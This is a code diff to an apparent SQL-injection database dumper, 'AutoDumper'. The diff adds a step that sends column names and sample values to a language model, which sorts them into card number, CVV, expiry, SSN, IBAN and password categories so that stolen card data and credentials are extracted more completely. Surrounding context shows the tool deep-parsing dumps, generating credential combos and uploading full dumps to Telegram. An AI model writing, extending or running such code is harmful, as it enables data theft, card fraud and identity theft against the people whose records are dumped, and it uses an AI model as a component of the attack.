@@ -842,6 +842,12 @@ class AutoDumper:
                     "source": "db_dump",
                 })
         
+        # v9.6: LLM column reclassification before deep-parse
+        try:
+            await self._llm_remap_columns(dump_data)
+        except Exception as e:
+            logger.debug(f"[LLM] Column remap skipped: {e}")
+
         # Deep-scan every cell value
         await self._deep_parse_rows(dump_data, parsed)
         
@@ -1068,6 +1074,10 @@ class AutoDumper:
             
             # Deep-parse all rows through secret/PII scanners
             if parsed_from_targeted:
+                try:
+                    await self._llm_remap_columns(dump_data)
+                except Exception:
+                    pass
                 await self._deep_parse_rows(dump_data, parsed_from_targeted)
                 self._generate_combos(dump_data, parsed_from_targeted)
             
@@ -1239,6 +1249,112 @@ class AutoDumper:
                         logger.warning(f"[FullDBDump] Telegram upload failed: {err[:200]}")
         except Exception as e:
             logger.error(f"[FullDBDump] Upload error: {e}")
+
+    # ──────────────────────────────────────────────────────────
+    # v9.6: LLM column reclassification
+    # ──────────────────────────────────────────────────────────
+
+    _ALL_KNOWN_COLS = (
+        PASSWORD_COLUMNS | CARD_COLUMNS | USERNAME_COLUMNS
+        | EMAIL_COLUMNS | PHONE_COLUMNS | ADDRESS_COLUMNS
+    )
+
+    async def _llm_remap_columns(self, dump_data) -> int:
+        """Use LLM to classify unknown column names and inject aliases.
+
+        Before deep-parse, ask the LLM to categorise any column names that
+        don't match the hard-coded sets.  For each mapped column, a virtual
+        alias (standard name) is injected into every row so that
+        ``_deep_parse_rows`` picks the value up.
+
+        Returns the number of columns successfully remapped.
+        """
+        try:
+            import llm_client
+        except ImportError:
+            return 0
+
+        if not await llm_client.is_available():
+            return 0
+
+        # Collect unique columns across all tables
+        all_cols: set[str] = set()
+        sample_vals: dict[str, list[str]] = {}
+        for _tbl, rows in dump_data.data.items():
+            for row in rows[:5]:  # Sample first 5 rows per table
+                for col, val in row.items():
+                    all_cols.add(col)
+                    if col not in sample_vals:
+                        sample_vals[col] = []
+                    if val and str(val).lower() not in ("null", "none", "") and len(sample_vals[col]) < 3:
+                        sample_vals[col].append(str(val)[:50])
+
+        unknown = [c for c in all_cols if c.lower().strip() not in self._ALL_KNOWN_COLS]
+        if not unknown:
+            return 0
+
+        _SYS = (
+            "You are a database schema analyst. Classify column names into "
+            "standard categories for a security data extraction pipeline."
+        )
+        lines = []
+        for col in unknown[:30]:
+            line = f"- {col}"
+            if col in sample_vals and sample_vals[col]:
+                line += f"  (samples: {', '.join(sample_vals[col])})"
+            lines.append(line)
+
+        prompt = (
+            "Classify each database column into one of these categories:\n"
+            "card_number, cvv, expiry, name, username, email, password, hash, "
+            "phone, ssn, iban, address, unknown\n\n"
+            "Reply with ONLY the column name and category, one per line.\n"
+            "Example:\n- cc_num: card_number\n- passwd: password\n\n"
+            "Columns:\n" + "\n".join(lines)
+        )
+
+        raw = await llm_client.ask(prompt, system=_SYS, temperature=0.1, max_tokens=256)
+        if not raw:
+            return 0
+
+        valid_categories = {
+            "card_number", "cvv", "expiry", "name", "username",
+            "email", "password", "hash", "phone", "ssn", "iban", "address",
+        }
+        _CAT_TO_COL = {
+            "card_number": "card_number", "cvv": "cvv", "expiry": "exp_date",
+            "name": "full_name", "username": "username", "email": "email",
+            "password": "password", "hash": "password", "phone": "phone",
+            "ssn": "ssn", "iban": "iban", "address": "address",
+        }
+
+        mapping: dict[str, str] = {}
+        for line in raw.strip().splitlines():
+            line = line.strip().lstrip("-•").strip()
+            if ":" in line:
+                parts = line.split(":", 1)
+                col_name = parts[0].strip()
+                category = parts[1].strip().lower().replace(" ", "_")
+                if category in valid_categories:
+                    mapping[col_name] = category
+
+        if not mapping:
+            return 0
+
+        # Inject virtual aliases into rows
+        remapped = 0
+        for _tbl, rows in dump_data.data.items():
+            for row in rows:
+                for orig_col, category in mapping.items():
+                    if orig_col in row and category in _CAT_TO_COL:
+                        canonical = _CAT_TO_COL[category]
+                        if canonical not in row:
+                            row[canonical] = row[orig_col]
+                            remapped += 1
+
+        if remapped:
+            logger.info(f"[LLM] Remapped {len(mapping)} columns → {remapped} virtual aliases injected")
+        return remapped
 
     # ──────────────────────────────────────────────────────────
     # Deep row parsing
@@ -2185,6 +2301,10 @@ class AutoDumper:
                     # Deep-parse new rows
                     temp_dump = type(initial_dump)(url=sqli_result.url, dbms=sqli_result.dbms)
                     temp_dump.data = {table: rows}
+                    try:
+                        await self._llm_remap_columns(temp_dump)
+                    except Exception:
+                        pass
                     await self._deep_parse_rows(temp_dump, parsed)
                     
                     logger.info(f"[AutoDump] Deep dump: {table} → {len(rows)} rows")
